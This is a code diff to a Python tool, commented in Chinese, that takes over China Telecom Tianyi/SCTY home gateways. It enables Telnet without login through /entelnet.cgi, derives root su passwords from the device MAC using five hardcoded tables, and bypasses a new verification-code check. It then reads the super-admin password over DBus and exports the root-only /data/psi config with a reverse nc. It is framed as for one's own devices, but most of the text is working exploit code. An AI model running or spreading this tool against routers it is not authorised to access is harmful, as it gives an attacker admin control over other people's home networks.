@@ -6,13 +6,13 @@
 
 流程（仅用于自有设备）：
   1. GET :8080/entelnet.cgi 免登录开 Telnet（会把 Telnet 账号重置为
-     telnetadmin / telnetadmin；关闭接口 /distelnet.cgi）
+     telnetadmin / telnetadmin；关闭接口 /distelnet.cgi）。
+     两种固件：老版直接回 SUCCESS；新版（如天邑 SCTY 新固件）先回
+     `BaseMac=(...)`，要拿 su 候选口令再 `?Verification_code=<码>` 才回 status=SUCCESS。
   2. Telnet 单次登录（uid=100，非 root）
   3. 从 /sys/class/net/br0/address（回退 eth0）读 MAC
-  4. 由 MAC 推导 3 个 su 候选，按 CT1→CT2→CT3 顺序试；失败必须等待
+  4. 由 MAC 推导 5 个 su 候选（公开五表算法），按 CT1→CT5 顺序试；失败必须等待
      （3 次错锁 60 秒，且与 Telnet 登录失败共用计数）
-     注：公开参考实现（generate_a1.py）的候选表有 5 张，本实现只收录了前 3 张，
-     命中第 4/5 张表的机型会在 su 阶段失败（不会盲猜）。
   5. 定位配置库 /data/psi（root-only）
   6. 导出并校验：PC 监听 + 设备 `nc <pc> <port> < /data/psi`（反向 nc，首选）
      或设备 curl --data-binary 上传（768G 实测有 curl）；比对 wc -c 与 md5sum
@@ -21,6 +21,14 @@
   8. 回 :8080 用 telecomadmin 登录并打开 super-only 页 MU_User_Management.html
      （>1000 字节且含 telecomadmin）。80 端口 LuCI 写死只认 useradmin，
      超管口令在 80 永远报密码错，不要在 80 上验证。
+
+新固件补充（2026-12 实测 TEWA/天邑 SCTY，ty_httpd 8080 + 前置 LuCI 80）：
+  * 8080 / 只回 JS 跳转，登录页在 /login.html；POST /login.cgi 的 password 字段
+    是 UTF-8 Base64（不是明文）；失败回 404。
+  * 超管口令有可能不在 psi（无 X_CT-COM_TeleComAccount），而是由 DBus 暴露：
+    `gdbus call --system --dest com.ctc.igd1 --object-path /com/ctc/igd1/Telecom/System
+     --method com.ctc.igd1.SysCmd.GetTAPasswd` → ('<口令>', uint32 0, '')。
+     extract() 在 su 成功后会先试这条（拿到了就直接 8080 验证返回）。
 
 注意：部分省份固件的 psi 里没有 X_CT-COM_TeleComAccount/Password（超管口令
 由云端下发），此时如实返回 no_telecom_password，不编造。
@@ -45,6 +53,10 @@ SU_TABLES = (
     "jbFmvVMqhBcwBnNkAGtAxRTpDHWzQuPmYXwyqpvngXIJRrsfcPWVSKdCQbNUTaMe",
     "eMaTUNbQCdKSVWPcfsrRJIXgnvpqywXYmPuQzWHDpTRxAtGAkNnBwcBhqMVvmFbj"
     "rStuEkFaBjKCsxCDTJUEDyEzHMhgZHfZNGSAedFYYbdtFgUaFkHJhskRwfdKcMXN",
+    "CbntTaMGFPWTSkdCtXIYRrsfaXyyqpvRbHWAJuPSAGtacRTpVKcmBnNevbFMvSMPDF"
+    "kEuRSDXCssCKjszEyDEUJCZfckghBHYFseASaNaUgFPfbYRLSubTkFKXMcKdfH",
+    "gXIJRrsfNXMcKdfwYXwZqpvnQuPmDHWzAGtQxRTpjbFmvVMqDCxsjBCKzEyDEUJT"
+    "HbCwBnIkZfHZghMHYASGFdeNcPWVSKdCaUgFtdbYRkshJHkFQbNUTaMeaFkLutSr",
 )
 
 PSI_PATH = "/data/psi"
@@ -55,9 +67,10 @@ SUPER_USER = "telecomadmin"
 
 # ─────────────────────────── SU 口令派生 ───────────────────────────
 def su_candidates(mac):
-    """由设备 MAC 返回 (CT1, CT2, CT3) 三个 SU 候选口令。
+    """由设备 MAC 返回 5 个 SU 候选口令（CT1..CT5）。
 
-    CT1=天邑博通版（768G/708E 命中），CT2=天邑另一分支，CT3=特艺。
+    CT1=天邑博通版（768G/708E 命中），CT2=天邑另一分支，CT3=特艺，
+    CT4=联通博通版，CT5=海思版（公开的 2026-01 五表算法）。
     """
     hex_clean = "".join(c for c in (mac or "").upper() if c in "0123456789ABCDEF")
     if len(hex_clean) < 12:
@@ -69,17 +82,23 @@ def su_candidates(mac):
         if 49 <= v <= 57:
             v10 = (v - 48) | j
             break
-    out = [[], [], []]
+    out = [[] for _ in SU_TABLES]
     for k in range(8):
         v15 = (v19[k] & v19[7 - k]) if k < 4 else (v19[k] | v19[k - 4])
         v16 = v15 + v10
         if v16 > 127:
             v10 = k
             v16 = k
-        for i in range(3):
+        for i in range(len(SU_TABLES)):
             out[i].append(SU_TABLES[i][v16])
         v10 += max(k, 1)
     return tuple("".join(x) for x in out)
+
+
+def parse_tapasswd(text):
+    """解析 gdbus GetTAPasswd 的输出：("pwd", uint32 0, '') → pwd；失败返回空串。"""
+    m = re.search(r"\('([^']*)',\s*uint32\s+0\b", text or "")
+    return m.group(1) if m else ""
 
 
 # ─────────────────────────── psi / LZW ───────────────────────────
@@ -260,12 +279,41 @@ class SctyWeb:
 
     # -- Telnet 开关（免登录） --
     def enable_telnet(self):
+        """开 Telnet。
+
+        两种固件：
+          * 老版：GET /entelnet.cgi 直接回 SUCCESS；
+          * 新版（天邑 SCTY 新固件）：先回 `BaseMac=(...)`，要用 su_candidates(mac)
+            算出的口令 GET /entelnet.cgi?Verification_code=<码>，回 status=SUCCESS 才算成功。
+        """
         try:
             body, st = self.http.get("/entelnet.cgi", raw=True)
         except Exception as e:
             log("WARN", "entelnet.cgi 请求失败：%s" % e)
             return False
-        return b"SUCCESS" in (body or b"").upper()
+        if b"SUCCESS" in (body or b"").upper():
+            return True
+        m = re.search(rb"BaseMac=\(([0-9A-Fa-f:]{12,17})\)", body or b"")
+        if not m:
+            return False
+        mac = m.group(1).decode("ascii", "replace")
+        cands = su_candidates(mac)
+        if not cands:
+            log("WARN", "entelnet.cgi 返回 BaseMac=%s，但算不出 su 候选" % mac)
+            return False
+        log("INFO", "entelnet.cgi 要求 Verification_code（BaseMac=%s），试 su 候选" % mac)
+        for idx, cand in enumerate(cands):
+            path = "/entelnet.cgi?Verification_code=" + urllib.parse.quote(cand, safe="")
+            try:
+                b2, st2 = self.http.get(path, raw=True)
+            except Exception as e:
+                log("WARN", "Verification_code 请求失败：%s" % e)
+                continue
+            if b"SUCCESS" in (b2 or b"").upper():
+                log("DATA", "Verification_code 命中 CT%d" % (idx + 1))
+                return True
+        log("WARN", "Verification_code 全部候选被拒")
+        return False
 
     def disable_telnet(self):
         try:
@@ -293,14 +341,19 @@ class SctyWeb:
         return "main.html" in (body or "")
 
     def login_post(self, user, password):
-        try:
-            body, st = self.http.post_form(
-                "/login.cgi",
-                {"username": user, "password": password, "save": ""})
-        except Exception:
-            return False
-        low = (body or "").lower()
-        return st == 200 and ("logout" in low or "welcome" in low)
+        """POST /login.cgi。新固件 password 字段是 UTF-8 Base64（失败回 404），旧版可能明文。"""
+        pw_b64 = base64.b64encode(password.encode()).decode()
+        for pw in (pw_b64, password):
+            try:
+                body, st = self.http.post_form(
+                    "/login.cgi",
+                    {"username": user, "password": pw, "save": ""})
+            except Exception:
+                continue
+            low = (body or "").lower()
+            if st == 200 and ("logout" in low or "welcome" in low):
+                return True
+        return False
 
     def is_super(self):
         """超管独占页：>1000 字节且含 telecomadmin（普通会话被弹回登录页）。"""
@@ -324,24 +377,25 @@ class SctyWeb:
 
 
 def probe_http(host, port=8080, timeout=5.0):
-    """只读探测：该端口首页是否天邑 SCTY ty_httpd 特征。"""
+    """只读探测：该端口首页（或其登录页）是否天邑 SCTY ty_httpd 特征。"""
     base = "http://%s:%d" % (host, port)
     h = Http(base, timeout)
-    try:
-        body, st = h.get("/")
-    except Exception:
-        return False
-    if st != 200:
-        return False
-    low = (body or "").lower()
-    if "cgi-bin/luci" in low or "luci-static" in low:
-        return False
     markers = ("login.cgi", "md_device_user", "ty_httpd", "scty")
-    if any(k in low for k in markers):
-        return True
-    # 电信天翼网关标题 + 该端口上没有 LuCI 字样（80 才是 LuCI）
-    if "中国电信智能网关" in (body or "") and "luci" not in low:
-        return True
+    for path in ("/", "/login.html"):
+        try:
+            body, st = h.get(path)
+        except Exception:
+            continue
+        if st != 200:
+            continue
+        low = (body or "").lower()
+        if "cgi-bin/luci" in low or "luci-static" in low:
+            continue
+        if any(k in low for k in markers):
+            return True
+        # 电信天翼网关标题 + 该端口上没有 LuCI 字样（80 才是 LuCI）
+        if "中国电信智能网关" in (body or "") and "luci" not in low:
+            return True
     return False
 
 
@@ -467,7 +521,12 @@ def _su_attempt(tn, password, timeout):
     if not r or r[0] != "#":
         return False
     uid = _cmd(tn, "id -u", timeout=3)
-    return (uid or "").strip() == "0"
+    if (uid or "").strip() == "0":
+        return True
+    # 部分固件的 busybox 没编 id applet，退回读 /proc/self/status
+    st = _cmd(tn, "cat /proc/self/status 2>/dev/null | grep ^Uid:", timeout=3) or ""
+    m = re.search(r"^Uid:\s*(\d+)", st, re.M)
+    return bool(m and m.group(1) == "0")
 
 
 # ─────────────────────────── 导出 psi ───────────────────────────
@@ -723,6 +782,31 @@ def extract(host, http_port=8080, telnet_port=23, export_method="auto",
             return fail("su_failed")
         su_password = hit
         res["su_password"] = hit
+
+        # [4b] 部分天邑 SCTY 新固件把超管 TA 口令放在 DBus 里：
+        #      com.ctc.igd1.SysCmd.GetTAPasswd → ('<pwd>', uint32 0, '')
+        try:
+            gd = _cmd(tn, "gdbus call --system --dest com.ctc.igd1 "
+                          "--object-path /com/ctc/igd1/Telecom/System "
+                          "--method com.ctc.igd1.SysCmd.GetTAPasswd 2>/dev/null",
+                      timeout=timeout)
+            ta = parse_tapasswd(gd or "")
+            if ta:
+                logf("DATA", "DBus GetTAPasswd 取到 TA 口令")
+                mode = web.verify_super(ta) if verify else None
+                if mode or not verify:
+                    res["super_password"] = ta
+                    res["verify_method"] = mode
+                    res["verified"] = bool(mode) if verify else None
+                    res["ok"] = True
+                    res["reason"] = ""
+                    if verify:
+                        logf("DATA", "验证通过（%s 登录，超管独占页可访问）" % mode.upper())
+                    logf("DATA", "telecomadmin 口令：%s" % ta)
+                    return res
+                logf("WARN", "DBus 返回的 TA 口令未通过 8080 超管页验证，继续 psi 流程")
+        except Exception as e:
+            logf("WARN", "DBus GetTAPasswd 尝试异常：%s" % e)
 
         # [5/7] 配置库
         logf("INFO", "[5/7] 定位配置库 %s" % PSI_PATH)
